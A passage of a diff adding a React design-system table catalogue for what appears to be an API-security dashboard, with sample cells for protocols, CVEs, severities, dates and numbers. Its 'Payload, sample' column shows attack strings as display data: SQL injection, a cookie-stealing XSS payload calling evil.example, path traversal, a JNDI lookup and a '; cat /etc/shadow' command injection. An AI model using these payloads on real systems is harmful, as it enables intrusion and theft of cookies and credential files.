+      name: 'Protocol',
+      component: 'Tag',
+      width: [96, 96, 96],
+      growth: 'fixed',
+      cells: values(
+        <Tag>REST</Tag>,
+        <Tag>GraphQL</Tag>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Tag>gRPC</Tag>,
+        <Tag>MCP</Tag>,
+        <Tag>SOAP</Tag>,
+      ),
+    },
+    {
+      id: 'parameter',
+      name: 'Request parameter',
+      component: 'ParameterPath',
+      width: [180, 240, 320],
+      growth: 'content',
+      cells: values(
+        <ParameterPath method='POST' segments={['body', 'email']} />,
+        <ParameterPath method='POST' segments={['body', 'user', 'addresses', '0', 'street']} />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <ParameterPath method='GET' segments={['query', 'id']} />,
+        <ParameterPath segments={['header', 'Cookie']} />,
+        <ParameterPath segments={['path', '2']} />,
+      ),
+    },
+    {
+      id: 'payload',
+      name: 'Payload, sample',
+      component: 'InlineCodeSnippet',
+      width: [200, 280, 380],
+      growth: 'content',
+      cells: values(
+        <InlineCodeSnippet
+          code="' OR 1=1 --"
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='<script>fetch("https://evil.example/c?"+document.cookie)</script>'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <InlineCodeSnippet
+          code='../../etc/passwd'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='${jndi:ldap://x}'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='; cat /etc/shadow'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+      ),
+    },
+    {
+      id: 'user-agent',
+      name: 'User agent',
+      component: "Code size='m'",
+      width: [180, 240, 320],
+      growth: 'content',
+      cells: values(
+        <Code size='m' truncate>
+          curl/8.4.0
+        </Code>,
+        <Code size='m' truncate>
+          Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15
+        </Code>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Code size='m' truncate>
+          python-requests/2.31
+        </Code>,
+        <Code size='m' truncate>
+          sqlmap/1.7
+        </Code>,
+        <Code size='m' truncate>
+          Go-http-client/2.0
+        </Code>,
+      ),
+    },
+    {
+      id: 'authentication',
+      name: 'Authentication',
+      component: 'Tag',
+      width: [100, 140, 180],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Bearer']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['OAuth 2.0']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Bearer', 'API key', 'Basic']}
+          itemRenderer={renderTag}
+        />,
+        <Text size='sm' color='secondary'>
+          None
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['API key']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Basic']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['mTLS']}
+          itemRenderer={renderTag}
+        />,
+      ),
+    },
+    {
+      id: 'country',
+      name: 'Country',
+      component: 'Country',
+      width: [120, 160, 220],
+      growth: 'content',
+      cells: values(
+        <Country code='NL'>
+          <CountryFlag />
+          <CountryName />
+        </Country>,
+        <Country code='AE'>
+          <CountryFlag />
+          <CountryName />
+        </Country>,
+        <OverflowList
+          className='gap-8'
+          items={['NL', 'DE', 'BR', 'JP'] as const}
+          itemRenderer={renderCountry}
+          overflowRenderer={renderMore}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Country code='DE'>
+          <CountryFlag />
+          <CountryName />
+        </Country>,
+        <Country code='BR'>
+          <CountryFlag />
+          <CountryName />
+        </Country>,
+        <Country code='JP'>
+          <CountryFlag />
+          <CountryName />
+        </Country>,
+      ),
+    },
+    // Identifiers
+    {
+      id: 'id',
+      name: 'ID',
+      component: 'InlineCodeSnippet',
+      width: [140, 200, 280],
+      growth: 'content',
+      cells: values(
+        <InlineCodeSnippet
+          code='log-demo'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='4bc509c6-a7f7-4f4e-800a-2f61c0d1e9b7'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <InlineCodeSnippet
+          code='acl_77b0e2'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='dep_8f2a91c41'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='rule-42'
+          size='sm'
+          className='inline-block max-w-full truncate align-middle'
+        />,
+      ),
+    },
+    {
+      id: 'code-value',
+      name: 'Code value',
+      component: 'InlineCodeSnippet copyable={false}',
+      width: [130, 180, 240],
+      growth: 'content',
+      cells: values(
+        <InlineCodeSnippet
+          code='application/json'
+          size='sm'
+          copyable={false}
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='Content-Security-Policy-Report-Only'
+          size='sm'
+          copyable={false}
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <InlineCodeSnippet
+          code='eu-west-1'
+          size='sm'
+          copyable={false}
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='v2'
+          size='sm'
+          copyable={false}
+          className='inline-block max-w-full truncate align-middle'
+        />,
+        <InlineCodeSnippet
+          code='true'
+          size='sm'
+          copyable={false}
+          className='inline-block max-w-full truncate align-middle'
+        />,
+      ),
+    },
+    {
+      id: 'secret',
+      name: 'Secret, token',
+      component: "Code size='m'",
+      width: [140, 180, 240],
+      growth: 'content',
+      cells: values(
+        <Code size='m' truncate>
+          wlrm_••••4f2a
+        </Code>,
+        <Code size='m' truncate>
+          wlrm_live_••••••••9Q4K
+        </Code>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Code size='m' truncate>
+          sk-••••TyTs
+        </Code>,
+        <Code size='m' truncate>
+          ••••••••
+        </Code>,
+        <Code size='m' truncate>
+          pk_••••h3uR
+        </Code>,
+      ),
+    },
+    {
+      id: 'cve',
+      name: 'CVE',
+      component: 'Tag + Bug',
+      width: [130, 170, 230],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CVE-2024-3094']}
+          itemRenderer={renderCve}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CVE-2021-44228']}
+          itemRenderer={renderCve}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CVE-2024-3094', 'CVE-2023-4863', 'CVE-2014-0160']}
+          itemRenderer={renderCve}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CVE-2023-4863']}
+          itemRenderer={renderCve}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CVE-2014-0160']}
+          itemRenderer={renderCve}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CVE-2017-5638']}
+          itemRenderer={renderCve}
+        />,
+      ),
+    },
+    {
+      id: 'cwe',
+      name: 'CWE, OWASP',
+      component: 'Tag',
+      width: [120, 160, 220],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CWE-89']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CWE-1321']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CWE-89', 'CWE-79', 'CWE-22', 'CWE-352']}
+          itemRenderer={renderTag}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['API1:2023']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['A03:2021']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['CWE-79']}
+          itemRenderer={renderTag}
+        />,
+      ),
+    },
+    {
+      id: 'ticket',
+      name: 'Ticket',
+      component: 'Link',
+      width: [100, 140, 190],
+      growth: 'content',
+      cells: values(
+        <Link size='md' href='#ticket' className='block truncate'>
+          WDS-212
+        </Link>,
+        <Link size='md' href='#ticket' className='block truncate'>
+          PLATFORM-10482
+        </Link>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Link size='md' href='#ticket' className='block truncate'>
+          INC-12
+        </Link>,
+        <Link size='md' href='#ticket' className='block truncate'>
+          SEC-7
+        </Link>,
+        <Link size='md' href='#ticket' className='block truncate'>
+          DESIGN-340
+        </Link>,
+      ),
+    },
+    {
+      id: 'version',
+      name: 'Version',
+      component: "Code size='m'",
+      width: [96, 96, 130],
+      growth: 'content',
+      cells: values(
+        <Code size='m' truncate>
+          5.5.0
+        </Code>,
+        <Code size='m' truncate>
+          6.0.0-rc.12
+        </Code>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Code size='m' truncate>
+          4.10.2
+        </Code>,
+        <Code size='m' truncate>
+          latest
+        </Code>,
+        <Code size='m' truncate>
+          0.9
+        </Code>,
+      ),
+    },
+    // Classification
+    {
+      id: 'status',
+      name: 'Status',
+      component: "Badge variant='dotted' type='secondary'",
+      width: [140, 140, 140],
+      growth: 'fixed',
+      cells: values(
+        <Badge variant='dotted' type='secondary' color='red'>
+          Blocked
+        </Badge>,
+        <Badge type='secondary' color='yellow'>
+          <TriangleAlert />
+          Needs attention
+        </Badge>,
+        SINGLE,
+        ALWAYS,
+        <Badge variant='dotted' type='secondary' color='green'>
+          Active
+        </Badge>,
+        <Badge variant='dotted' type='secondary' color='blue'>
+          In progress
+        </Badge>,
+        <Badge variant='dotted' type='secondary' color='gray'>
+          Deactivated
+        </Badge>,
+      ),
+    },
+    {
+      id: 'severity',
+      name: 'Severity, risk',
+      component: 'Badge',
+      width: [110, 110, 110],
+      growth: 'fixed',
+      cells: values(
+        <Badge color='w-orange'>High</Badge>,
+        <Badge color='red'>Critical</Badge>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Badge color='red'>Critical</Badge>,
+        <Badge color='yellow'>Medium</Badge>,
+        <Badge color='slate'>Low</Badge>,
+      ),
+    },
+    {
+      id: 'risk-score',
+      name: 'Risk score',
+      component: 'Badge + Text',
+      width: [130, 130, 130],
+      growth: 'fixed',
+      cells: values(
+        <HStack gap={8}>
+          <Badge color='w-orange'>High</Badge>
+          <Text size='sm'>7.5</Text>
+        </HStack>,
+        <HStack gap={8}>
+          <Badge color='red'>Critical</Badge>
+          <Text size='sm'>10.0</Text>
+        </HStack>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <HStack gap={8}>
+          <Badge color='red'>Critical</Badge>
+          <Text size='sm'>9.8</Text>
+        </HStack>,
+        <HStack gap={8}>
+          <Badge color='yellow'>Medium</Badge>
+          <Text size='sm'>5.0</Text>
+        </HStack>,
+        <HStack gap={8}>
+          <Badge color='slate'>Low</Badge>
+          <Text size='sm'>1.0</Text>
+        </HStack>,
+      ),
+    },
+    {
+      id: 'attack-type',
+      name: 'Attack type, category',
+      component: 'OverflowList of Tag',
+      width: [130, 180, 240],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['SQLi']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Server-side template injection']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['SQLi', 'XSS', 'RCE', 'Path traversal']}
+          itemRenderer={renderTag}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Path traversal']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Brute force']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['BOLA']}
+          itemRenderer={renderTag}
+        />,
+      ),
+    },
+    {
+      id: 'list-type',
+      name: 'List type',
+      component: "Badge variant='dotted' type='text'",
+      width: [120, 120, 120],
+      growth: 'fixed',
+      cells: values(
+        <Badge variant='dotted' type='text' color='red'>
+          Block list
+        </Badge>,
+        <Badge variant='dotted' type='text' color='green'>
+          Allow list
+        </Badge>,
+        SINGLE,
+        ALWAYS,
+        <Badge variant='dotted' type='text' color='red'>
+          Block list
+        </Badge>,
+        <Badge variant='dotted' type='text' color='green'>
+          Allow list
+        </Badge>,
+        <Badge variant='dotted' type='text' color='red'>
+          Block list
+        </Badge>,
+      ),
+    },
+    {
+      id: 'scope',
+      name: 'Scope',
+      component: "Badge variant='dotted' type='text'",
+      width: [120, 150, 200],
+      growth: 'content',
+      cells: values(
+        <HStack gap={4}>
+          <Badge variant='dotted' type='text' color='violet'>
+            Organization
+          </Badge>
+        </HStack>,
+        <HStack gap={4}>
+          <Badge variant='dotted' type='text' color='blue'>
+            payments-gateway-eu-west-1
+          </Badge>
+        </HStack>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <HStack gap={4}>
+          <Badge variant='dotted' type='text' color='blue'>
+            checkout-prod
+          </Badge>
+        </HStack>,
+        <HStack gap={4}>
+          <Lock size='sm' className='text-icon-secondary' />
+          <Badge variant='dotted' type='text' color='violet'>
+            Organization
+          </Badge>
+        </HStack>,
+        <HStack gap={4}>
+          <Badge variant='dotted' type='text' color='violet'>
+            Global
+          </Badge>
+        </HStack>,
+      ),
+    },
+    {
+      id: 'type',
+      name: 'Type (plain)',
+      component: 'Text',
+      width: [80, 120, 160],
+      growth: 'content',
+      cells: values(
+        <Text size='sm' truncate>
+          Lua
+        </Text>,
+        <Text size='sm' truncate>
+          WAAP Connector
+        </Text>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Text size='sm' truncate>
+          Inline WAAP
+        </Text>,
+        <Text size='sm' truncate>
+          Splunk HEC
+        </Text>,
+        <Text size='sm' truncate>
+          Webhook
+        </Text>,
+      ),
+    },
+    {
+      id: 'role-type',
+      name: 'Role type',
+      component: 'Tag',
+      width: [120, 120, 120],
+      growth: 'fixed',
+      cells: values(
+        <Tag>Predefined</Tag>,
+        <Tag>Predefined</Tag>,
+        SINGLE,
+        ALWAYS,
+        <Tag>Managed</Tag>,
+        <Tag>Custom</Tag>,
+        <Tag>Custom</Tag>,
+      ),
+    },
+    {
+      id: 'source',
+      name: 'Owner, source',
+      component: 'Text',
+      width: [100, 140, 180],
+      growth: 'content',
+      cells: values(
+        <Text size='sm' truncate>
+          Wallarm managed
+        </Text>,
+        <Text size='sm' truncate>
+          Passive Detection
+        </Text>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Text size='sm' truncate>
+          Custom
+        </Text>,
+        <Text size='sm' truncate>
+          Predefined
+        </Text>,
+        <Text size='sm' truncate>
+          Active scan
+        </Text>,
+      ),
+    },
+    {
+      id: 'summary',
+      name: 'Composition summary',
+      component: 'Text, details in secondary',
+      width: [160, 220, 300],
+      growth: 'content',
+      cells: values(
+        <Text size='sm' truncate>
+          Mixed <span className='text-text-secondary'>· 1 IP range, 1 IP list</span>
+        </Text>,
+        <Text size='sm' truncate>
+          Mixed <span className='text-text-secondary'>· 12 IP ranges, 3 IP lists, 2 countries</span>
+        </Text>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Text size='sm' truncate>
+          IP <span className='text-text-secondary'>· 4 IP ranges</span>
+        </Text>,
+        <Text size='sm' truncate>
+          Deployments <span className='text-text-secondary'>· 7</span>
+        </Text>,
+        <Text size='sm' truncate>
+          Group <span className='text-text-secondary'>· Infrastructure Admins</span>
+        </Text>,
+      ),
+    },
+    {
+      id: 'sensitive-data',
+      name: 'Sensitive data',
+      component: 'OverflowList of Tag',
+      width: [140, 180, 240],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Email']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Payment card number']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Email', 'Phone', 'Token', 'SSN', 'Password', 'Address']}
+          itemRenderer={renderTag}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Token']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['SSN']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Password']}
+          itemRenderer={renderTag}
+        />,
+      ),
+    },
+    {
+      id: 'tags',
+      name: 'Tags, labels',
+      component: 'OverflowList of Tag',
+      width: [200, 256, 340],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['production']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['customer-facing-payment-services']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['production', 'eu', 'pci', 'tier-1', 'legacy']}
+          itemRenderer={renderTag}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['staging']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['internal', 'eu']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['deprecated']}
+          itemRenderer={renderTag}
+        />,
+      ),
+    },
+    {
+      id: 'tag-count',
+      name: 'Tag with a count',
+      component: 'Tag, count in secondary',
+      width: [200, 260, 350],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={[['Core authentication', 4]] as [string, number][]}
+          itemRenderer={renderCounted}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={[['Infrastructure discovery', 128]] as [string, number][]}
+          itemRenderer={renderCounted}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={
+            [
+              ['Core authentication', 4],
+              ['Discovery', 2],
+              ['Billing', 9],
+              ['Attacks', 1],
+            ] as [string, number][]
+          }
+          itemRenderer={renderCounted}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={[['API Sessions', 10]] as [string, number][]}
+          itemRenderer={renderCounted}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={[['Attacks', 1]] as [string, number][]}
+          itemRenderer={renderCounted}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={[['Billing', 0]] as [string, number][]}
+          itemRenderer={renderCounted}
+        />,
+      ),
+    },
+    // Time
+    {
+      id: 'recency',
+      name: 'Recency',
+      component: 'FormatDateTime',
+      width: [110, 140, 180],
+      growth: 'content',
+      cells: values(
+        <FormatDateTime value='2026-12-14T08:31:00' />,
+        <FormatDateTime value='2026-11-22T10:00:00' />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          Never
+        </Text>,
+        <FormatDateTime value='2026-12-14T10:26:00' />,
+        <FormatDateTime value='2026-12-13T18:02:00' />,
+        <FormatDateTime value='2025-09-30T23:59:00' />,
+      ),
+    },
+    {
+      id: 'moment',
+      name: 'Exact moment',
+      component: "FormatDateTime format='datetime' layout='inline'",
+      width: [180, 220, 280],
+      growth: 'content',
+      cells: values(
+        <FormatDateTime value='2026-12-14T10:31:39' format='datetime' layout='inline' />,
+        <FormatDateTime value='2025-09-30T23:59:59' format='datetime' layout='inline' />,
+        SINGLE,
+        ALWAYS,
+        <FormatDateTime value='2026-12-14T09:58:02' format='datetime' layout='inline' />,
+        <FormatDateTime value='2026-12-13T18:02:11' format='datetime' layout='inline' />,
+        <FormatDateTime value='2026-01-02T00:00:00' format='datetime' layout='inline' />,
+      ),
+    },
+    {
+      id: 'day',
+      name: 'Day',
+      component: "FormatDateTime format='date'",
+      width: [110, 140, 180],
+      growth: 'content',
+      cells: values(
+        <FormatDateTime value='2026-12-17T00:00:00' format='date' />,
+        <FormatDateTime value='2027-11-30T00:00:00' format='date' />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          Never
+        </Text>,
+        <FormatDateTime value='2026-12-15T00:00:00' format='date' />,
+        <FormatDateTime value='2026-03-01T00:00:00' format='date' />,
+        <FormatDateTime value='2025-09-30T00:00:00' format='date' />,
+      ),
+    },
+    {
+      id: 'duration',
+      name: 'Duration',
+      component: 'FormatDuration',
+      width: [96, 96, 96],
+      growth: 'fixed',
+      align: 'right',
+      cells: values(
+        <FormatDuration value={136_000} />,
+        <FormatDuration value={273_600_000} />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <FormatDuration value={418} />,
+        <FormatDuration value={16_000} />,
+        <FormatDuration value={3_900_000} />,
+      ),
+    },
+    // Numbers
+    {
+      id: 'count',
+      name: 'Count',
+      component: 'FormatNumber',
+      width: [96, 96, 96],
+      growth: 'fixed',
+      align: 'right',
+      cells: values(
+        <FormatNumber value={664} />,
+        <FormatNumber value={1_204_551_000} />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <FormatNumber value={0} />,
+        <FormatNumber value={3612} />,
+        <FormatNumber value={38_900} />,
+      ),
+    },
+    {
+      id: 'share',
+      name: 'Share',
+      component: "FormatNumber type='percent'",
+      width: [96, 96, 96],
+      growth: 'fixed',
+      align: 'right',
+      cells: values(
+        <FormatNumber value={12.4} type='percent' decimals={1} />,
+        <FormatNumber value={100} type='percent' decimals={1} />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <FormatNumber value={0} type='percent' decimals={1} />,
+        <FormatNumber value={0.1} type='percent' decimals={1} />,
+        <FormatNumber value={87.5} type='percent' decimals={1} />,
+      ),
+    },
+    {
+      id: 'size',
+      name: 'Size',
+      component: "FormatNumber type='byte'",
+      width: [96, 96, 96],
+      growth: 'fixed',
+      align: 'right',
+      cells: values(
+        <FormatNumber value={4_200_000} type='byte' />,
+        <FormatNumber value={512_700_000_000} type='byte' />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <FormatNumber value={0} type='byte' />,
+        <FormatNumber value={812} type='byte' />,
+        <FormatNumber value={1100} type='byte' />,
+      ),
+    },
+    {
+      id: 'part-of-whole',
+      name: 'Part of a whole',
+      component: "FormatNumber notation='standard'",
+      width: [160, 160, 160],
+      growth: 'fixed',
+      align: 'right',
+      cells: values(
+        <Text size='sm' truncate>
+          <FormatNumber value={2475} notation='standard' typography='inherit' /> /{' '}
+          <FormatNumber value={2475} notation='standard' typography='inherit' />
+        </Text>,
+        <Text size='sm' truncate>
+          <FormatNumber value={12_480} notation='standard' typography='inherit' /> /{' '}
+          <FormatNumber value={120_000} notation='standard' typography='inherit' />
+        </Text>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Text size='sm' truncate>
+          <FormatNumber value={0} notation='standard' typography='inherit' /> /{' '}
+          <FormatNumber value={12} notation='standard' typography='inherit' />
+        </Text>,
+        <Text size='sm' truncate>
+          <FormatNumber value={3} notation='standard' typography='inherit' /> /{' '}
+          <FormatNumber value={5} notation='standard' typography='inherit' />
+        </Text>,
+        <Text size='sm' truncate>
+          <FormatNumber value={1} notation='standard' typography='inherit' /> /{' '}
+          <FormatNumber value={1} notation='standard' typography='inherit' />
+        </Text>,
+      ),
+    },
+    {
+      id: 'quantity',
+      name: 'Quantity with a unit',
+      component: 'FormatNumber unit',
+      width: [110, 140, 190],
+      growth: 'content',
+      cells: values(
+        <FormatNumber value={8} unit='recipients' />,
+        <FormatNumber value={1204} unit='endpoints' notation='standard' />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <FormatNumber value={1} unit='recipient' />,
+        <FormatNumber value={0} unit='nodes' />,
+        <FormatNumber value={142} unit='endpoints' />,
+      ),
+    },
+    {
+      id: 'value-caption',
+      name: 'Value with a caption',
+      component: 'Text over Text',
+      width: [110, 140, 190],
+      growth: 'content',
+      cells: values(
+        <VStack gap={0} align='stretch'>
+          <Text size='sm'>100%</Text>
+          <Text size='xs' color='secondary' truncate>
+            1.5k of 1.5k
+          </Text>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <Text size='sm'>99.98%</Text>
+          <Text size='xs' color='secondary' truncate>
+            1,204,551 of 1,204,790
+          </Text>
+        </VStack>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <VStack gap={0} align='stretch'>
+          <Text size='sm'>0%</Text>
+          <Text size='xs' color='secondary' truncate>
+            0 of 12
+          </Text>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <Text size='sm'>87%</Text>
+          <Text size='xs' color='secondary' truncate>
+            870 of 1k
+          </Text>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <Text size='sm'>12</Text>
+          <Text size='xs' color='secondary' truncate>
+            of 48 nodes
+          </Text>
+        </VStack>,
+      ),
+    },
+    {
+      id: 'counter',
+      name: 'Counter badge',
+      component: 'NumericBadge',
+      width: [96, 96, 96],
+      growth: 'fixed',
+      cells: values(
+        <NumericBadge>4</NumericBadge>,
+        <NumericBadge>99+</NumericBadge>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <NumericBadge>1</NumericBadge>,
+        <NumericBadge>12</NumericBadge>,
+        <NumericBadge>27</NumericBadge>,
+      ),
+    },
+    {
+      id: 'delta',
+      name: 'Change',
+      component: "Badge type='text-color'",
+      width: [110, 110, 110],
+      growth: 'fixed',
+      align: 'right',
+      cells: values(
+        <Badge type='secondary' color='red'>
+          <ArrowUp />
+          12%
+        </Badge>,
+        <Badge type='secondary' color='red'>
+          <ArrowUp />
+          1,240%
+        </Badge>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Badge type='secondary' color='green'>
+          <ArrowDown />
+          8%
+        </Badge>,
+        <Badge type='secondary' color='slate'>
+          0%
+        </Badge>,
+        <Badge type='secondary' color='red'>
+          <ArrowUp />
+          3%
+        </Badge>,
+      ),
+    },
+    {
+      id: 'trend',
+      name: 'Trend',
+      component: 'MetricSparkline',
+      width: [140, 140, 140],
+      growth: 'fixed',
+      cells: values(
+        <MetricSparkline
+          className='h-24 w-full'
+          color='neutral'
+          data={[6, 10, 8, 15, 12, 18, 14, 20, 17].map((value, day) => ({
+            x: `Day ${day + 1}`,
+            value,
+          }))}
+        />,
+        <MetricSparkline
+          className='h-24 w-full'
+          color='negative'
+          data={[4, 5, 4, 6, 21, 7, 5, 4, 5].map((value, day) => ({ x: `Day ${day + 1}`, value }))}
+        />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <MetricSparkline
+          className='h-24 w-full'
+          color='neutral'
+          data={[12, 12, 12, 12, 12].map((value, day) => ({ x: `Day ${day + 1}`, value }))}
+        />,
+        <MetricSparkline
+          className='h-24 w-full'
+          color='neutral'
+          data={[20, 17, 18, 13, 14, 9, 10, 5, 4].map((value, day) => ({
+            x: `Day ${day + 1}`,
+            value,
+          }))}
+        />,
+        <MetricSparkline
+          className='h-24 w-full'
+          color='neutral'
+          data={[4, 7, 6, 12, 11, 16, 15, 20, 21].map((value, day) => ({
+            x: `Day ${day + 1}`,
+            value,
+          }))}
+        />,
+      ),
+    },
+    // Yes and no
+    {
+      id: 'boolean',
+      name: 'Fact, yes or no',
+      component: 'Text',
+      width: [96, 96, 96],
+      growth: 'fixed',
+      cells: values(
+        <Text size='sm' color='secondary'>
+          No
+        </Text>,
+        <Text size='sm' color='secondary'>
+          No
+        </Text>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Text size='sm' truncate>
+          Yes
+        </Text>,
+        <Text size='sm' color='secondary'>
+          No
+        </Text>,
+        <Text size='sm' truncate>
+          Yes
+        </Text>,
+      ),
+    },
+    {
+      id: 'setting',
+      name: 'Setting (rare)',
+      component: 'Switch',
